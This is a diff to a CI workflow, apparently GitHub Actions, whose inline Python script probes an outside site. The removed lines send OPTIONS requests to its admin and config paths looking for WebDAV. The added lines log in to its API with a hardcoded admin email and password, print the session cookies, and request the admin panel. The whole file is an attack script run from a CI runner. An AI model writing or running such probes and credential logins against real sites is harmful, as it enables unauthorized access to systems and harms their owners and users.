@@ -5,11 +5,12 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: dav
+      - name: apisess
         run: |
           python3 - <<'PY'
           import requests
-          B='https://mining.aipopo.click'
-          for p in ['/backend/admin/','/backend/config/','/admin/','/assets/']:
-            r=requests.options(B+p,timeout=10); print('OPT',p,r.status_code,r.headers.get('allow'),r.headers.get('dav'),len(r.content),r.text[:100].replace('\n',' '),flush=True)
+          B='https://mining.aipopo.click'; s=requests.Session()
+          r=s.post(B+'/api/auth/login',json={'email':'massadmin1798426261@mailinator.com','password':'KnownAdmin!2026'},timeout=15); print('APILOG',r.status_code,r.text[:200],s.cookies.get_dict(),r.headers.get('set-cookie'),flush=True)
+          r=s.get(B+'/api/auth/profile',timeout=10); print('APIPROF',r.status_code,r.text[:180],flush=True)
+          r=s.get(B+'/admin/index.php',allow_redirects=False,timeout=10); print('ADMINI',r.status_code,r.headers.get('location'),len(r.content),r.text[:160].replace('\n',' '),flush=True)
           PY
